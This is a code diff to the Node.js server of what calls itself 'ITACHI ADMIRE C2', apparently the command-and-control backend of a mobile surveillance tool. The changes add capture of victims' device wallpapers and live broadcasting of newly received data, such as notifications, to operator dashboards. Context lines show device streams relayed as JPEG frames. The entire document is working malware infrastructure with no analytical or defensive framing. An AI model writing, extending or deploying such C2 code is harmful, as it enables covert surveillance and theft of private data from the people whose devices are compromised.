@@ -1,5 +1,5 @@
 // server.js — ITACHI ADMIRE C2
-// Fix: WebSocketServer accepts all /ws/* paths (agent + dashboard)
+// Fix: WebSocketServer accepts all /ws/* paths (agent + dashboard) + wallpaper heartbeat + live data push
 
 const express = require('express');
 const http = require('http');
@@ -121,6 +121,9 @@ function ingestAgentMessage(dev, msg) {
     dev.network = msg.network || dev.network;
     if (typeof msg.battery === 'number') dev.battery = msg.battery;
     dev.battery_status = msg.battery_status || dev.battery_status;
+    if (typeof msg.wallpaper_b64 === 'string' && msg.wallpaper_b64.length > 0) {
+      dev.wallpaper_b64 = msg.wallpaper_b64;
+    }
     pushDeviceState(dev);
     return;
   }
@@ -139,10 +142,14 @@ function ingestAgentMessage(dev, msg) {
     const kind = msg.kind || 'notifications';
     const items = Array.isArray(msg.items) ? msg.items : [];
     routeKindItems(dev, kind, items);
+    broadcastDataKind(dev.id, kind);
     return;
   }
 
-  if (msg.kind) routeKindItems(dev, msg.kind, [msg]);
+  if (msg.kind) {
+    routeKindItems(dev, msg.kind, [msg]);
+    broadcastDataKind(dev.id, msg.kind);
+  }
 }
 
 function routeKindItems(dev, kind, items) {
@@ -269,6 +276,12 @@ function routeKindItems(dev, kind, items) {
 
 // ---------- Broadcasts ----------
 function dashboardsFor(deviceId) { return dashboardClients.get(deviceId) || new Set(); }
+
+function broadcastDataKind(deviceId, kind) {
+  const msg = JSON.stringify({ type: 'data', kind, deviceId });
+  for (const ws of dashboardsFor(deviceId)) if (ws.readyState === 1) try { ws.send(msg); } catch (_) {}
+  for (const ws of globalDashboards) if (ws.readyState === 1) try { ws.send(msg); } catch (_) {}
+}
 
 function broadcastFrame(deviceId, stream, jpeg_b64) {
   const msg = JSON.stringify({ type: 'frame', stream, jpeg_b64 });
